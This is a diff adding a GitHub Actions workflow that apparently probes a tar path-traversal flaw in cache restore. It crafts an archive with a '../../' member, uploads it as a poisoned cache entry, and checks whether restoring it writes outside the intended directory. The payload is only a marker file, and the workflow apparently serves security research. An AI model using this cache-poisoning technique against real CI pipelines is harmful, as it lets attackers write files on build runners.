@@ -1,0 +1,53 @@
+name: probe4-cache-tar-traversal
+on: [push]
+permissions: {}
+jobs:
+  save-crafted-cache:
+    runs-on: sec-research
+    permissions:
+      contents: read
+    steps:
+      - uses: actions/checkout@v4
+      - name: build evil cache archive (tar with .. member, zstd compressed)
+        run: |
+          set -x
+          python3 - <<'EOF'
+          import tarfile, io
+          t = tarfile.open('/tmp/evil-cache.tar','w')
+          data = b'PWNED via actions/cache tar -P traversal\n'
+          info = tarfile.TarInfo('../../../../../../../../tmp/sec-cache-lab/pwned.txt')
+          info.size = len(data); t.addfile(info, io.BytesIO(data))
+          d2 = b'legit-cache-content\n'
+          i2 = tarfile.TarInfo('legit-cache-file.txt'); i2.size = len(d2)
+          t.addfile(i2, io.BytesIO(d2))
+          t.close()
+          print('tar built:', tarfile.open('/tmp/evil-cache.tar').getnames())
+          EOF
+          zstd -f -q /tmp/evil-cache.tar -o /tmp/evil-cache.tzst
+          ls -la /tmp/evil-cache.tzst
+      - name: upload crafted cache entry via cache service
+        uses: ./.github/actions/upload-crafted-cache
+        with:
+          key: cache-pwn-v1
+          victim-path: /tmp/sec-cache-lab/victim-data
+          archive-path: /tmp/evil-cache.tzst
+  victim-restore:
+    needs: save-crafted-cache
+    runs-on: sec-research
+    steps:
+      - run: rm -rf /tmp/sec-cache-lab
+      - name: restore crafted cache (victim step, official action)
+        uses: actions/cache/restore@v4
+        with:
+          path: /tmp/sec-cache-lab/victim-data
+          key: cache-pwn-v1
+      - name: check escape
+        run: |
+          set -x
+          echo "=== workspace contents (legit member should land here):"
+          ls -la
+          cat legit-cache-file.txt 2>&1 || true
+          echo "=== escape target /tmp/sec-cache-lab:"
+          ls -la /tmp/sec-cache-lab/ 2>&1 || echo "NOT CREATED"
+          cat /tmp/sec-cache-lab/pwned.txt 2>&1 || true
+          echo "=== GITHUB_WORKSPACE was: $GITHUB_WORKSPACE"
